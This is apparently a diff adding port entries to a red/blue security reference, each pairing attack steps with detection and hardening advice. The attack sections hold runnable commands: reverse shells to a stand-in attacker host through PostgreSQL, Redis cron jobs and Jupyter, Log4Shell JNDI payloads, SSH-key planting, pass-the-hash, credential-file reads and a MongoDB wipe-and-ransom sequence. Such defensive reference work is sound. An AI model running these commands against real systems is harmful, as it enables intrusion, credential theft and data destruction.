+    red:{exploit:"1. BlueKeep vulnerability check:\n   nmap --script rdp-vuln-ms12-020 <target>\n   use auxiliary/scanner/rdp/cve_2019_0708_bluekeep\n\n2. Brute force credentials:\n   crowbar -b rdp -s <target>/32 -u administrator -C passwords.txt\n   hydra -t 1 -V -f -l administrator -P rockyou.txt rdp://<target>\n\n3. Pass-the-Hash (no password needed):\n   Invoke-Mimikatz -Command 'sekurlsa::pth /user:admin /domain:. /ntlm:<hash> /run:mstsc.exe'\n   xfreerdp /u:admin /pth:<NTLM> /v:<target>\n\n4. NLA bypass (if NLA not enforced):\n   Downgrade via MITM with Seth.py",
+      tools:"Metasploit BlueKeep, Crowbar, Hydra, ncrack, nmap rdp scripts, Mimikatz, xfreerdp, Seth",
+      impact:"Full GUI desktop access, ransomware deployment, credential harvest via keylogging, domain pivot — #1 ransomware entry vector worldwide"},
+    blue:{detect:"CRITICAL: Alert on ANY failed RDP login from external IPs.\nMonitor Event ID 4625 (failed logon, Type 10 = RDP).\nMonitor Event ID 4624 Type 10 (successful RDP).\nAlert on brute force: >10 attempts/minute from single IP.\nUse Microsoft Defender for Identity.\nDeploy honeypot RDP listener on port 3389 — any hit = alert.",
+      harden:"NEVER expose RDP directly to internet — place behind VPN.\nEnable Network Level Authentication (NLA) — mandatory.\nMFA for all RDP access.\nChange from default port 3389 (reduces noise).\nApply BlueKeep patch: KB4499175\nImplement RDP Gateway for controlled access.\nAccount lockout: 5 attempts → 30 min lockout.",
+      mitigate:"Take host offline if actively attacked.\nRotate ALL credentials — assume ransomware may already be staged.\nCheck for lateral movement: review Event ID 4624 across all hosts.\nRestore from CLEAN OFFLINE backup.\nFull IR engagement — treat as full compromise.\nScan network for additional compromised hosts."}},
+
+  5432:{service:"PostgreSQL",severity:"HIGH",cves:["CVE-2019-10164","CVE-2018-10915","CVE-2022-1552"],
+    summary:"PostgreSQL with weak credentials can be exploited via COPY TO/FROM PROGRAM to execute OS commands. Default trust authentication in pg_hba.conf is a critical misconfiguration that allows passwordless access.",
+    red:{exploit:"1. Brute force:\n   hydra -L users.txt -P pass.txt postgres://<target>\n   use auxiliary/scanner/postgres/postgres_login\n\n2. OS command execution (if postgres superuser):\n   COPY (SELECT '') TO PROGRAM 'id > /tmp/out';\n   COPY (SELECT '') TO PROGRAM \n     'bash -c \"bash -i >& /dev/tcp/attacker/4444 0>&1\"';\n\n3. Check trust auth (passwordless):\n   psql -h <target> -U postgres -c '\\l'\n\n4. CVE-2019-10164 — privilege escalation:\n   ALTER SYSTEM SET archive_cleanup_command='id > /tmp/out';\n   SELECT pg_reload_conf();",
+      tools:"Hydra, Metasploit postgres_login/postgres_copy_from_stdin, nmap --script pgsql-brute, psql, pgAdmin",
+      impact:"Database exfiltration, OS command execution as postgres user, file system access, lateral movement via trust auth"},
+    blue:{detect:"Block 5432 externally — never internet-facing.\nMonitor pg_log for authentication failures.\nAlert on COPY TO PROGRAM from non-superuser accounts.\nEnable pgaudit extension for detailed query logging.",
+      harden:"Bind to localhost: listen_addresses = 'localhost'\nEdit pg_hba.conf — change 'trust' to 'md5' or 'scram-sha-256':\n  host all all 0.0.0.0/0 scram-sha-256\nSet strong postgres password: \\password postgres\nRevoke superuser from application accounts.\nPatch PostgreSQL to latest version.",
+      mitigate:"Rotate all PostgreSQL credentials immediately.\nAudit pg_log for COPY TO PROGRAM execution history.\nCheck OS for persistence from planted OS commands.\nReview pg_hba.conf for trust entries.\nAudit pg_user for unexpected superuser grants."}},
+
+  5900:{service:"VNC",severity:"CRITICAL",cves:["CVE-2019-15681","CVE-2020-14415","CVE-2023-28771"],
+    summary:"VNC provides full graphical desktop access and is frequently configured with weak or no passwords. LibVNCServer CVE-2019-15681 is a critical unauthenticated memory disclosure. VNC traffic is unencrypted by default.",
+    red:{exploit:"1. Check for no-auth or weak password:\n   nmap --script vnc-info,vnc-brute <target>\n\n2. Brute force:\n   hydra -P /usr/share/wordlists/rockyou.txt vnc://<target>\n   use auxiliary/scanner/vnc/vnc_login\n\n3. CVE-2019-15681 memory disclosure:\n   use auxiliary/gather/libvncserver_heartbeat\n\n4. Connect with no/weak password:\n   vncviewer <target>:5900",
+      tools:"Hydra, Metasploit vnc_login, nmap --script vnc-*, vncviewer, crowbar -b vnc",
+      impact:"Full graphical desktop access, screenshot/keylog capability, file access — equivalent to physical keyboard/mouse on the machine"},
+    blue:{detect:"Alert on ANY external connection to ports 5900-5910.\nMonitor VNC auth failures.\nVNC should NEVER be internet-facing.\nLog all VNC session connections.",
+      harden:"Disable VNC entirely if not needed:\n  systemctl disable vncserver\nIf required: tunnel via SSH only:\n  ssh -L 5901:localhost:5901 user@server\nSet strong VNC password (min 8 chars).\nBind to localhost only.\nConsider replacing with RDP + NLA or VPN + VNC.",
+      mitigate:"Kill VNC service immediately.\nRotate system passwords.\nAudit session logs for accessed files/data.\nCheck for installed persistence: cron, .bashrc, systemd.\nAssume keylogger may have captured all typed credentials."}},
+
+  6379:{service:"Redis",severity:"CRITICAL",cves:["CVE-2022-0543","CVE-2023-28425","CVE-2021-32675"],
+    summary:"Redis has no authentication by default and is the most commonly exposed unauthenticated database on the internet. Attackers write SSH keys, cron jobs, or webshells to disk with zero credentials. Primary cryptomining target.",
+    red:{exploit:"1. Check for no-auth:\n   redis-cli -h <target> ping\n   redis-cli -h <target> INFO server\n\n2. Write SSH public key (instant root access):\n   redis-cli -h <target> CONFIG SET dir /root/.ssh\n   redis-cli -h <target> CONFIG SET dbfilename authorized_keys\n   redis-cli -h <target> SET pwn \"\\n\\nssh-rsa AAAA...<your_pubkey>\\n\\n\"\n   redis-cli -h <target> BGSAVE\n\n3. Write cron reverse shell:\n   redis-cli -h <target> CONFIG SET dir /etc/cron.d\n   redis-cli -h <target> CONFIG SET dbfilename shell\n   redis-cli -h <target> SET x \"* * * * * root bash -i >& /dev/tcp/attacker/4444 0>&1\\n\"\n   redis-cli -h <target> BGSAVE\n\n4. Lua RCE CVE-2022-0543 (with weak auth):\n   eval 'local io_l = package.loadlib(\"/usr/lib/x86_64-linux-gnu/liblua5.1.so.0\",\"luaopen_io\"); local io = io_l(); local f = io.popen(\"id\",\"r\"); local res = f:read(\"*a\"); f:close(); return res' 0",
+      tools:"redis-cli, Metasploit redis_unauth_exec, nmap --script redis-info, redis-rogue-server",
+      impact:"Unauthenticated root SSH access, arbitrary OS command execution via cron, webshell deployment, cryptominer installation — full host takeover, zero credentials needed"},
+    blue:{detect:"CRITICAL: Block port 6379 externally immediately.\nAlert on CONFIG SET commands from any external IP.\nMonitor for BGSAVE following CONFIG SET (IOC for key/cron write).\nWatch for modifications to /root/.ssh/authorized_keys.\nAlert on new files in /etc/cron.d.",
+      harden:"Bind to localhost only:\n  bind 127.0.0.1\nEnable authentication:\n  requirepass YourStrongPasswordHere\nEnable protected mode:\n  protected-mode yes\nRename dangerous commands:\n  rename-command CONFIG \"\"\n  rename-command BGSAVE \"\"\nRun as non-root user.\nUse Redis ACLs (v6+) for granular permissions.",
+      mitigate:"Take offline immediately.\nAudit:\n  /root/.ssh/authorized_keys  (new keys?)\n  /etc/cron.d/  (new files?)\n  /var/www/  (webshells?)\nRemove all malicious entries.\nRotate all system credentials.\nScan for active cryptominer processes: top, ps aux\nKill miner processes and remove persistence."}},
+
+  8080:{service:"HTTP-Alt",severity:"HIGH",cves:["CVE-2017-5638","CVE-2021-44228","CVE-2020-17530"],
+    summary:"Port 8080 hosts application servers (Tomcat, JBoss, Jenkins, WebLogic, Spring). Apache Struts CVE-2017-5638 compromised Equifax. Log4Shell affects nearly all Java apps on this port. Jenkins unauthenticated script console gives instant RCE.",
+    red:{exploit:"1. Identify service:\n   curl -I http://<target>:8080\n   nmap -sV -p 8080 <target>\n\n2. Apache Struts CVE-2017-5638:\n   use exploit/multi/http/struts2_content_type_ognl\n\n3. Log4Shell CVE-2021-44228:\n   Inject in headers: User-Agent: ${jndi:ldap://attacker.com/a}\n   Also try: X-Forwarded-For, Referer, Username fields\n   Use marshalsec to serve LDAP payload\n\n4. Tomcat Manager deployment (brute then WAR shell):\n   use auxiliary/scanner/http/tomcat_mgr_login\n   use exploit/multi/http/tomcat_mgr_upload\n\n5. Jenkins unauthenticated script console:\n   curl http://<target>:8080/script\n   POST: script=def+cmd='id'.execute().text; println(cmd)",
+      tools:"Metasploit struts2/tomcat/log4shell modules, nmap http-* scripts, Burp Suite, curl, log4shell-scan",
+      impact:"RCE on application server, full server compromise, lateral movement to backend databases, Log4Shell affects huge range of enterprise Java software"},
+    blue:{detect:"Monitor access logs for OGNL injection: %24%7B, ${.\nAlert on ${jndi: in ANY header or parameter — Log4Shell.\nWatch for WAR file deployment in Tomcat Manager logs.\nAlert on Jenkins /script or /scriptText endpoint access.\nBlock outbound LDAP/DNS from application servers (Log4Shell C2).",
+      harden:"Log4j: upgrade to 2.17.1+ immediately.\nDisable Tomcat Manager in production.\nJenkins: enable auth, place behind VPN.\nImplement WAF with Log4Shell rules.\nSet log4j2.formatMsgNoLookups=true as interim mitigation.\nRemove example/default applications from Tomcat.",
+      mitigate:"Log4Shell: check for outbound LDAP/DNS connections as compromise IOC.\nRotate all application credentials and API keys.\nAudit for deployed webshells and backdoors.\nReview application logs for JNDI lookup attempts.\nPatch immediately — Log4Shell is trivially weaponised."}},
+
+  8888:{service:"Jupyter",severity:"CRITICAL",cves:["CVE-2022-21697","CVE-2018-21030"],
+    summary:"Jupyter Notebook/Lab exposed without authentication grants immediate Python code execution on the server. Extremely common misconfiguration in data science and cloud environments. Requires no exploit — just open a browser.",
+    red:{exploit:"1. Check for unauthenticated Jupyter:\n   curl http://<target>:8888\n   nmap --script http-title -p 8888 <target>\n   (Look for 'Jupyter' in title)\n\n2. If no token/password — open browser, go to /tree\n   New → Python3 notebook\n\n3. Instant OS command execution in notebook cell:\n   import os\n   os.system('id')\n   os.system('cat /etc/passwd')\n   os.system('cat ~/.aws/credentials')\n\n4. Reverse shell from notebook:\n   import socket,subprocess,os\n   s=socket.socket()\n   s.connect(('attacker',4444))\n   os.dup2(s.fileno(),0); os.dup2(s.fileno(),1); os.dup2(s.fileno(),2)\n   subprocess.call(['/bin/sh','-i'])",
+      tools:"Browser, curl, nmap --script http-title, Python",
+      impact:"Instant arbitrary code execution, full filesystem access, cloud credential theft from environment variables, cryptominer deployment — zero exploitation skill required"},
+    blue:{detect:"Alert on ANY external connection to port 8888.\nMonitor Jupyter server logs for new kernel spawns.\nWatch for subprocess/os.system calls.\nCloud: alert on unusual IAM API calls following Jupyter exposure.",
+      harden:"NEVER expose Jupyter externally.\nBind to localhost: jupyter notebook --ip=127.0.0.1\nAlways set token: jupyter notebook --NotebookApp.token='strongtoken'\nUse JupyterHub with SSO for multi-user environments.\nTunnel via SSH: ssh -L 8888:localhost:8888 user@server\nRun in container with read-only filesystem mount.",
+      mitigate:"Kill Jupyter process immediately.\nAudit all .ipynb files for malicious code cells.\nCheck environment variables: printenv | grep -i 'key\\|secret\\|token\\|password'\nRotate all cloud IAM credentials.\nAudit cloud API calls for exfiltration."}},
+
+  9200:{service:"Elasticsearch",severity:"CRITICAL",cves:["CVE-2021-22145","CVE-2015-1427","CVE-2014-3120"],
+    summary:"Elasticsearch without authentication exposes the full database via HTTP API. Billions of records have been leaked from misconfigured ES clusters. Groovy/Painless script injection enabled RCE in older versions. No exploit required — just HTTP GET requests.",
+    red:{exploit:"1. Check for no-auth and list indices:\n   curl http://<target>:9200/_cat/indices?v\n   curl http://<target>:9200/_cluster/health?pretty\n\n2. Dump all data from index:\n   curl http://<target>:9200/<index_name>/_search?size=10000&pretty\n\n3. Dump using elasticsearch-dump:\n   elasticdump --input=http://<target>:9200/<index> --output=dump.json\n\n4. Check .kibana for app credentials:\n   curl http://<target>:9200/.kibana/_search\n\n5. CVE-2015-1427 Groovy sandbox escape:\n   POST /_search with script:{lang:groovy,script:'Runtime.exec(\"id\")'",
+      tools:"curl, elasticsearch-dump, nmap http-* (look for ES headers), Metasploit elasticsearch modules",
+      impact:"Complete exfiltration of all indexed data (databases, logs, PII, API keys, credentials), potential RCE — massive data breach vector, GDPR notification obligations"},
+    blue:{detect:"Block ports 9200 and 9300 externally immediately.\nMonitor X-Pack security logs for unauthorised access.\nAlert on _cat/indices or _search requests from external IPs.\nWatch for large bulk _search requests (data exfiltration indicator).",
+      harden:"Enable X-Pack security (free since ES 6.8+):\n  xpack.security.enabled: true\nBind to localhost: network.host: 127.0.0.1\nFirewall 9200/9300 to app server IPs only.\nRequire HTTPS and authentication.\nDisable dynamic scripting (older versions).",
+      mitigate:"Take offline immediately.\nAssess what data was exposed — may require breach notification (GDPR/DPA).\nEnable X-Pack security before bringing back online.\nRotate any credentials stored in Elasticsearch indices.\nConduct data inventory — what PII was exposed?\nNotify DPA if personal data was breached."}},
+
+  27017:{service:"MongoDB",severity:"CRITICAL",cves:["CVE-2021-20328","CVE-2019-2392"],
+    summary:"MongoDB without authentication (default in older versions) exposes all databases via direct connection. Hundreds of thousands of MongoDB instances have been ransomed — attackers wipe data and demand Bitcoin. Zero exploit required.",
+    red:{exploit:"1. Connect with no authentication:\n   mongo --host <target> --port 27017\n   (if prompt appears — you're in)\n\n2. Enumerate databases and collections:\n   show dbs\n   use <database>\n   show collections\n   db.<collection>.findOne()\n\n3. Bulk exfiltration:\n   mongodump -h <target> --out /tmp/dump\n   mongoexport -h <target> -d <db> -c <col> -o /tmp/data.json\n\n4. Ransom attack:\n   use <database>\n   db.dropDatabase()\n   db.createCollection('README')\n   db.README.insert({note:'Pay 0.1 BTC to recover your data'})",
+      tools:"mongo shell, mongodump, mongoexport, nmap --script mongodb-info,mongodb-databases",
+      impact:"Complete database exfiltration of all collections, ransom/wipe attack, credential and PII exposure, mandatory breach notification obligations"},
+    blue:{detect:"Block port 27017 externally immediately.\nEnable MongoDB audit log:\n  auditLog: {destination: file, path: /var/log/mongodb/audit.json}\nAlert on connections from non-app-server IPs.\nMonitor for dropDatabase commands — ransomware IOC.",
+      harden:"Enable authentication:\n  security:\n    authorization: enabled\nCreate admin user:\n  db.createUser({user:'admin',pwd:'StrongPass',roles:['root']})\nBind to app server IP:\n  net.bindIp: 127.0.0.1,<appserver_ip>\nDisable HTTP interface (legacy versions: --nohttpinterface).\nUse TLS for replication.",
+      mitigate:"If ransomed:\n1. Do NOT pay ransom — data may be gone anyway\n2. Restore from backup immediately\n3. Enable authentication before reconnecting\nRotate all app credentials stored in MongoDB.\nAssess data exposure for breach notification.\nCheck for new admin accounts added by attacker:\n  db.system.users.find()"}},
+
+  // ---- NEW PORTS ----
+
+  69:{service:"TFTP",severity:"HIGH",cves:["CVE-2008-2161","CVE-2009-0271"],
+    summary:"TFTP (Trivial File Transfer Protocol) has no authentication whatsoever. Used for PXE booting and network device config backups. Attackers use it to read network device configs containing plaintext credentials or upload malicious firmware.",
+    red:{exploit:"1. Connect and list/read files (no auth required):\n   tftp <target>\n   tftp> get /etc/passwd\n   tftp> get startup-config\n\n2. Read Cisco/network device running configs:\n   tftp -g -r running-config <target>\n\n3. Scan for readable files:\n   tftpbrute.pl <target> wordlist.txt\n\n4. Upload malicious file if write enabled:\n   tftp> put backdoor.sh /cron/backdoor.sh",
+      tools:"tftp client, tftpbrute, Metasploit auxiliary/scanner/tftp/tftpbrute, nmap --script tftp-enum",
+      impact:"Read network device configs with plaintext credentials, firmware extraction, upload backdoors if write access enabled"},
+    blue:{detect:"Alert on any inbound UDP 69 from external IPs.\nLog all TFTP requests — many servers log to syslog.\nMonitor for access to sensitive files (running-config, startup-config).",
+      harden:"Disable TFTP if not required: remove tftpd package.\nIf needed for PXE: restrict with firewall to internal VLAN only.\nDisable write access: remove -c flag from tftpd.\nPlace TFTP server in isolated management VLAN.",
+      mitigate:"Rotate all credentials found in configs.\nAudit what files were accessed.\nCheck for uploaded files.\nReview network device configs for changes."}},
+
+  79:{service:"Finger",severity:"MEDIUM",cves:["CVE-1999-0197","CVE-1999-0612"],
+    summary:"The Finger protocol exposes user account information including login names, real names, last login times, and whether users are currently logged in. Enables user enumeration for targeted attacks. Should not exist on any modern system.",
+    red:{exploit:"1. Enumerate all users:\n   finger @<target>\n   finger -l @<target>\n\n2. Query specific user:\n   finger root@<target>\n   finger admin@<target>\n\n3. Finger bounce (relay through target):\n   finger user@host1@target\n\n4. Use for username harvesting prior to brute force",
+      tools:"finger, nmap --script finger, Metasploit auxiliary/scanner/finger/finger_users",
+      impact:"Full user enumeration (usernames, real names, last login, shell), enables targeted brute force and phishing"},
+    blue:{detect:"Alert on any connection to port 79.\nMonitor for finger queries from external IPs.",
+      harden:"Disable and remove finger daemon immediately:\n  systemctl disable finger\n  apt remove fingerd\nThis service has no legitimate use on internet-facing systems.",
+      mitigate:"Remove service. Audit what user data was exposed. Enforce strong passwords on all enumerated accounts."}},
+
+  111:{service:"RPC Portmapper",severity:"HIGH",cves:["CVE-2017-8779","CVE-2010-2064"],
+    summary:"RPC Portmapper maps RPC service numbers to network port numbers. Exposes what RPC services are running (NFS, NIS, etc.). Direct attack vector and used to enumerate further services for exploitation.",
+    red:{exploit:"1. Enumerate RPC services:\n   rpcinfo -p <target>\n   nmap --script rpcinfo <target>\n\n2. List NFS exports (often leads to port 2049):\n   showmount -e <target>\n\n3. NIS/YP enumeration:\n   ypcat -d domain -h <target> passwd\n\n4. Use portmapper to locate and attack NFS:\n   mount -t nfs <target>:/<export> /mnt/",
+      tools:"rpcinfo, showmount, nmap --script rpcinfo nfs-*, ypcat, Metasploit",
+      impact:"Full RPC service enumeration, NFS share mounting, NIS password database access"},
+    blue:{detect:"Block port 111 at perimeter — should never be internet-facing.\nMonitor rpcbind logs for enumeration.\nAlert on showmount queries from non-authorised hosts.",
+      harden:"Block TCP/UDP 111 at firewall.\nDisable rpcbind if NFS/NIS not required:\n  systemctl disable rpcbind\nIf NFS needed: restrict exports in /etc/exports to specific IPs.",
+      mitigate:"Disable RPC services not in use.\nAudit NFS exports for sensitive data.\nRestrict /etc/exports immediately."}},
+
+  389:{service:"LDAP",severity:"HIGH",cves:["CVE-2021-44228","CVE-2020-36179","CVE-2022-26134"],
+    summary:"LDAP without encryption exposes directory queries in plaintext. Anonymous binds reveal user accounts, groups, and AD structure. Used as a pivot for Log4Shell exploitation and Active Directory enumeration.",
+    red:{exploit:"1. Anonymous bind check:\n   ldapsearch -x -h <target> -b '' -s base\n\n2. Full AD user enumeration:\n   ldapsearch -x -h <target> -b 'dc=domain,dc=com' '(objectClass=user)'\n\n3. Extract password policy:\n   ldapsearch -x -h <target> -b 'dc=domain,dc=com' '(objectClass=passwordSettings)'\n\n4. Log4Shell LDAP vector:\n   Inject: ${jndi:ldap://<attacker>/a} into user-controlled fields\n\n5. BloodHound AD attack path mapping:\n   SharpHound.exe --CollectionMethods All",
+      tools:"ldapsearch, ldapenum, BloodHound, SharpHound, nmap --script ldap-rootdse,ldap-brute,ldap-search",
+      impact:"Full AD user/group/computer enumeration, attack path to Domain Admin, Log4Shell RCE vector, password policy disclosure"},
+    blue:{detect:"Alert on anonymous LDAP binds.\nMonitor for bulk enumeration queries.\nWatch for JNDI LDAP patterns in app logs (Log4Shell).\nEnable AD audit logging: Account Logon and Directory Service Access.",
+      harden:"Disable anonymous LDAP binds via AD settings.\nEnforce LDAPS (port 636) — block plain 389 at firewall.\nRequire auth for all directory queries.\nImplement LDAP signing and channel binding.",
+      mitigate:"Disable anonymous access.\nAudit what was enumerated.\nCheck for Log4Shell IOCs (outbound LDAP from app servers).\nReset service account passwords."}},
+
+  512:{service:"rexec",severity:"CRITICAL",cves:["CVE-1999-0618"],
+    summary:"rexec allows remote command execution using a username and password over an unencrypted connection. Legacy Unix r-service that should not exist on any modern system. Credentials sent in plaintext.",
+    red:{exploit:"1. Connect and execute commands:\n   rexec <target> -l root -p password 'id'\n\n2. Capture credentials with Wireshark:\n   Filter: tcp.port==512\n\n3. Brute force:\n   use auxiliary/scanner/rservices/rexec_login",
+      tools:"rexec client, Wireshark, Metasploit auxiliary/scanner/rservices/rexec_login",
+      impact:"Remote command execution, plaintext credential interception, full system compromise"},
+    blue:{detect:"Alert on ANY connection to port 512. This service should not exist.",
+      harden:"Disable immediately:\n  systemctl disable rexec\nRemove r-services: apt remove rsh-server\nReplace with SSH.",
+      mitigate:"Disable service. Assume credentials compromised. Rotate all passwords."}},
+
+  513:{service:"rlogin",severity:"CRITICAL",cves:["CVE-1999-0651","CVE-1999-0228"],
+    summary:"rlogin provides remote login with trust-based authentication via .rhosts files. A machine listed in .rhosts can log in without a password. Trivially bypassed and completely insecure.",
+    red:{exploit:"1. Check .rhosts trust relationships:\n   rlogin -l root <target>\n   (succeeds if attacker IP is in .rhosts)\n\n2. Exploit trust relationships:\n   If any trusted host is compromised, pivot to target\n   rlogin -l root <target> from trusted host\n\n3. Brute force:\n   use auxiliary/scanner/rservices/rlogin_login",
+      tools:"rlogin, Metasploit rlogin_login, nmap --script rlogin-brute",
+      impact:"Password-free root login via .rhosts trust, full system access, lateral movement through trust chains"},
+    blue:{detect:"Alert on any connection to port 513.",
+      harden:"Remove r-services completely: apt remove rsh-server rsh-client\nDelete all .rhosts and /etc/hosts.equiv files:\n  find / -name .rhosts -delete\nReplace with SSH key-based auth.",
+      mitigate:"Remove .rhosts files. Disable service. Audit trust relationships across all systems."}},
+
+  514:{service:"RSH / Syslog",severity:"HIGH",cves:["CVE-1999-0022","CVE-2014-3683"],
+    summary:"Port 514 TCP is RSH (Remote Shell) — unauthenticated remote command execution based on IP trust. Port 514 UDP is Syslog — can be used for log injection. RSH is trivially exploitable; syslog injection can corrupt SIEM data.",
+    red:{exploit:"1. RSH (TCP 514) — execute without password:\n   rsh <target> -l root id\n   rsh <target> -l root 'cat /etc/shadow'\n\n2. Exploit .rhosts trust:\n   Any IP in .rhosts gets command execution\n\n3. Syslog injection (UDP 514):\n   Send fake log entries to corrupt SIEM:\n   logger -n <target> -P 514 'ACCEPTED root from 10.0.0.1'",
+      tools:"rsh client, Metasploit rsh_login, netcat for syslog injection",
+      impact:"Unauthenticated remote command execution (RSH), SIEM/log corruption via syslog injection, evidence tampering"},
+    blue:{detect:"Alert on TCP connections to 514 (RSH).\nValidate syslog message integrity — watch for forged entries.\nUse TLS syslog (RFC 5425) to prevent injection.",
+      harden:"Remove RSH: apt remove rsh-server\nUse TLS-encrypted syslog (rsyslog with TLS, port 6514).\nValidate syslog sources by IP.",
+      mitigate:"Disable RSH. Review syslog for injected/forged entries. Validate log integrity from backup."}},
+
+  554:{service:"RTSP",severity:"MEDIUM",cves:["CVE-2022-26259","CVE-2020-25170","CVE-2021-36260"],
+    summary:"RTSP (Real Time Streaming Protocol) is used by IP cameras and surveillance systems. Hikvision and Dahua cameras have had multiple critical CVEs. Default credentials are extremely common. Exposed cameras can be viewed or hijacked.",
+    red:{exploit:"1. Identify camera/streaming device:\n   nmap -sV -p 554 <target>\n\n2. Try default credentials:\n   admin:admin, admin:12345, root:pass\n   Use: use auxiliary/scanner/rtsp/rtsp_easy_bruteforce\n\n3. Access stream (if auth bypassed):\n   vlc rtsp://<target>:554/stream\n   ffplay rtsp://<target>/live\n\n4. Hikvision auth bypass CVE-2021-36260:\n   curl http://<target>/SDK/webLanguage --data '<xml>...'\n\n5. Shodan search: 'port:554 has_screenshot:true'",
+      tools:"VLC, ffplay, Metasploit rtsp modules, nmap --script rtsp-methods, cameradar",
+      impact:"Unauthorised access to camera feeds, physical security compromise, network pivoting via camera OS, credential harvest"},
+    blue:{detect:"Monitor for RTSP connections from external IPs.\nAlert on multiple failed auth attempts.\nCheck for Shodan/Censys indexing of your IP range.",
+      harden:"Block port 554 from internet — use VPN for remote access.\nChange all default camera credentials immediately.\nPatch Hikvision/Dahua firmware.\nSegment cameras on isolated IoT VLAN.\nDisable UPnP on routers.",
+      mitigate:"Block external access immediately.\nChange all credentials.\nPatch firmware — CVE-2021-36260 gives full root on Hikvision.\nAudit camera footage for unauthorised viewing periods."}},
+
+  623:{service:"IPMI/BMC",severity:"CRITICAL",cves:["CVE-2013-4786","CVE-2014-8272","CVE-2023-34329"],
+    summary:"IPMI (Intelligent Platform Management Interface) provides out-of-band server management. The RAKP authentication flaw (CVE-2013-4786) allows unauthenticated retrieval of password hashes. AMI BMC CVE-2023-34329 allows authentication bypass. Default credentials are widespread.",
+    red:{exploit:"1. Detect IPMI:\n   nmap -sU -p 623 --script ipmi-version <target>\n\n2. RAKP hash dump (CVE-2013-4786 — no auth needed):\n   use auxiliary/scanner/ipmi/ipmi_dumphashes\n   (Dumps HMAC-SHA1 hashes — crack offline with hashcat)\n\n3. Crack with hashcat:\n   hashcat -m 7300 hashes.txt rockyou.txt\n\n4. Default credentials:\n   admin:admin, ADMIN:ADMIN, root:root\n   use auxiliary/scanner/ipmi/ipmi_login\n\n5. AMI bypass CVE-2023-34329:\n   POST /api/login with specific header manipulation",
+      tools:"Metasploit ipmi modules, hashcat, ipmitool, nmap --script ipmi-*",
+      impact:"Full server control (power cycle, console access, OS reinstall), firmware backdoor installation, hypervisor-level persistence — survives OS reinstall"},
+    blue:{detect:"IPMI should NEVER be internet-facing.\nAlert on any external UDP 623 traffic.\nMonitor IPMI access logs for unusual logins.\nAlert on firmware update attempts outside change windows.",
+      harden:"Block UDP/TCP 623 at perimeter — absolute rule.\nChange default IPMI credentials immediately.\nIsolate BMC on dedicated management VLAN.\nDisable IPMI if not needed.\nPatch BMC firmware regularly.\nUse complex passwords — RAKP hashes are crackable.",
+      mitigate:"Assume full server compromise if IPMI was exposed.\nRotate all credentials.\nVerify firmware integrity.\nCheck for persistent backdoors at BMC level.\nConsider OS rebuild."}},
+
+  631:{service:"IPP / CUPS",severity:"MEDIUM",cves:["CVE-2024-47176","CVE-2024-47076","CVE-2024-47175"],
+    summary:"CUPS (Common Unix Printing System) Internet Printing Protocol. CVE-2024-47176 is a critical 9.9 CVSS unauthenticated RCE chain allowing remote attackers to execute code when a user prints. Affects virtually all Linux systems with cups-browsed running.",
+    red:{exploit:"1. Check for vulnerable CUPS:\n   nmap -sU -p 631 <target>\n   curl http://<target>:631\n\n2. CVE-2024-47176 RCE chain:\n   Send UDP packet to port 631 advertising malicious printer\n   Wait for victim to print → code executes\n\n3. Unauthenticated printer addition:\n   curl -X POST http://<target>:631/printers/\n\n4. Information disclosure:\n   curl http://<target>:631/printers  → lists all printers and configs",
+      tools:"curl, nmap, cups-browsed exploit PoC (github), nc for UDP packet crafting",
+      impact:"Remote code execution when user prints, information disclosure, CUPS service manipulation"},
+    blue:{detect:"Alert on external connections to port 631.\nMonitor cups-browsed log: /var/log/cups/\nWatch for unexpected new printer additions.",
+      harden:"Disable cups-browsed if not needed:\n  systemctl disable cups-browsed\n  systemctl stop cups-browsed\nBlock UDP/TCP 631 at perimeter.\nPatch CUPS to version 2.4.11+.\nBind CUPS to localhost only.",
+      mitigate:"Stop cups-browsed immediately.\nPatch to latest CUPS version.\nAudit print job logs for malicious activity."}},
+
+  873:{service:"rsync",severity:"HIGH",cves:["CVE-2022-29154","CVE-2024-12084","CVE-2007-6200"],
+    summary:"rsync without authentication allows anyone to list and download all exposed modules (directories). Frequently misconfigured to expose sensitive data. CVE-2024-12084 is a heap buffer overflow enabling RCE. Default configs often allow anonymous read.",
+    red:{exploit:"1. List available modules (no auth):\n   rsync rsync://<target>/\n\n2. Download entire module:\n   rsync -av rsync://<target>/<module>/ ./loot/\n\n3. Write files if upload permitted:\n   rsync -av ./backdoor.sh rsync://<target>/<module>/cron/\n\n4. CVE-2024-12084 heap overflow:\n   Use updated PoC against rsync daemon <3.3.0\n\n5. Read sensitive files:\n   rsync rsync://<target>/etc/passwd ./",
+      tools:"rsync client, nmap --script rsync-list-modules, Metasploit",
+      impact:"Full data exfiltration of exposed directories, file upload for backdoor placement, RCE via CVE-2024-12084"},
+    blue:{detect:"Alert on external connections to port 873.\nLog all rsync module access in rsyncd.conf:\n  log file = /var/log/rsyncd.log\nMonitor for bulk data transfers.",
+      harden:"Require auth for all modules:\n  [module]\n  auth users = backup\n  secrets file = /etc/rsyncd.secrets\nBlock 873 externally.\nRestrict hosts: hosts allow = 192.168.1.0/24\nPatch rsync to 3.3.0+.",
+      mitigate:"Disable public access immediately.\nAudit what data was downloaded.\nRemove any uploaded malicious files.\nRotate credentials for any sensitive data exposed."}},
+
+  902:{service:"VMware ESXi",severity:"CRITICAL",cves:["CVE-2021-21985","CVE-2021-22005","CVE-2022-22954"],
+    summary:"VMware ESXi management ports. Multiple critical CVEs including VMSA-2021-0014 heap overflow. ESXiArgs ransomware targeted port 427/902 extensively in 2023. Unauthenticated RCE possible on unpatched instances.",
+    red:{exploit:"1. Identify ESXi version:\n   nmap -sV -p 902 <target>\n   curl -k https://<target>/sdk\n\n2. CVE-2021-22005 arbitrary file write:\n   use exploit/linux/http/vmware_vcenter_uploadova_rce\n\n3. CVE-2022-22954 SSTI RCE:\n   curl -k 'https://<target>/catalog-portal/ui/oauth/verify?error=&deviceUdid=${'cmd'}\n\n4. ESXiArgs ransomware check:\n   shodan search 'product:VMware ESXi port:902'\n\n5. Default/weak credentials on vSphere:\n   use auxiliary/scanner/vmware/vmware_enum_permissions",
+      tools:"Metasploit vmware modules, nmap, curl, vmware-run, PowerCLI",
+      impact:"Full hypervisor compromise, all guest VMs accessible, mass VM encryption (ransomware), complete infrastructure takeover"},
+    blue:{detect:"CRITICAL: Block port 902 from internet immediately.\nMonitor vSphere logs for auth failures.\nAlert on unusual VM snapshot/clone operations.\nWatch for bulk VM power operations (ransomware IOC).",
+      harden:"Block 443/902 from internet — management via VPN only.\nApply all VMware security patches immediately.\nEnable vSphere MFA.\nRestrict management access to specific admin IPs.\nEnable VM Encryption for sensitive workloads.",
